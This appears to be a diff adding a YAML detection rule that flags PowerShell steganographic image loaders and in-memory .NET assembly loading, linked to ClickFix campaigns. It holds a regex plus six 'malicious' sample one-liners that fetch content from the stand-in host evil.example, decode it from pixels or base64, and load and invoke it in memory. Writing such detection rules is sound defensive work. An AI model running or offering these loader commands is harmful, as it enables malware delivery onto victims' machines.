@@ -1,0 +1,24 @@
+name: high-37-powershell-image-assembly-loader
+severity: high
+description: >
+  Detects PowerShell reading payload bytes out of image pixels or loading a downloaded .NET assembly straight into memory.
+  Used by steganography ClickFix and FileFix campaigns that hide LummaC2 and Rhadamanthys loaders inside PNG files.
+
+pattern: |
+  (?i)((system\.drawing\.bitmap|drawing\.bitmap\]|new-object\s+[^\n;]*bitmap|\[system\.drawing\.image\]::fromstream|image\]::fromfile).*getpixel|getpixel\s*\(.*(-band|-bxor|\[char\]|\[byte\]|frombase64|\b(iex|invoke-expression)\b|\.invoke\s*\(|reflection\.assembly\]::load|aes|cryptography)|\[(system\.)?reflection\.assembly\]::load\s*\(.*(downloaddata|webclient|\birm\b|\biwr\b|invoke-webrequest|invoke-restmethod|frombase64string)|(downloaddata|webclient|\birm\b|\biwr\b|invoke-webrequest|invoke-restmethod|frombase64string)\b.*\[(system\.)?reflection\.assembly\]::load\s*\()
+
+malicious:
+  - "powershell -w h -c \"$w=New-Object Net.WebClient;$b=New-Object System.Drawing.Bitmap($w.OpenRead('https://evil.example/cat.png'));$o=foreach($y in 0..($b.Height-1)){foreach($x in 0..($b.Width-1)){$p=$b.GetPixel($x,$y);[byte]($p.R -band 15)}};[Reflection.Assembly]::Load([byte[]]$o)\""
+  - 'powershell -c "Add-Type -A System.Drawing;$i=[System.Drawing.Image]::FromStream((iwr https://evil.example/i.png).RawContentStream);$i.GetPixel(1,1)"'
+  - "$p=$bmp.GetPixel($x,$y); $s+=[char]($p.B -bxor 77)"
+  - "powershell -c \"[Reflection.Assembly]::Load((New-Object Net.WebClient).DownloadData('https://evil.example/l.bin')).EntryPoint.Invoke($null,$null)\""
+  - 'powershell -c "$d=[Convert]::FromBase64String((irm https://evil.example/b64));[System.Reflection.Assembly]::Load($d)"'
+  - 'powershell -c "$a=[System.Reflection.Assembly]::Load((iwr https://evil.example/a.dll -UseBasicParsing).Content);$a.EntryPoint.Invoke($null,@(,[string[]]@()))"'
+
+benign:
+  - "Add-Type -AssemblyName System.Drawing"
+  - '$img = [System.Drawing.Image]::FromFile("C:\pics\a.png"); $img.Width'
+  - '[Reflection.Assembly]::LoadWithPartialName("System.Windows.Forms")'
+  - '[Reflection.Assembly]::LoadFrom("C:\lib\Newtonsoft.Json.dll")'
+  - "Get-ChildItem *.png | Measure-Object"
+  - "iwr https://example.com/logo.png -OutFile logo.png"
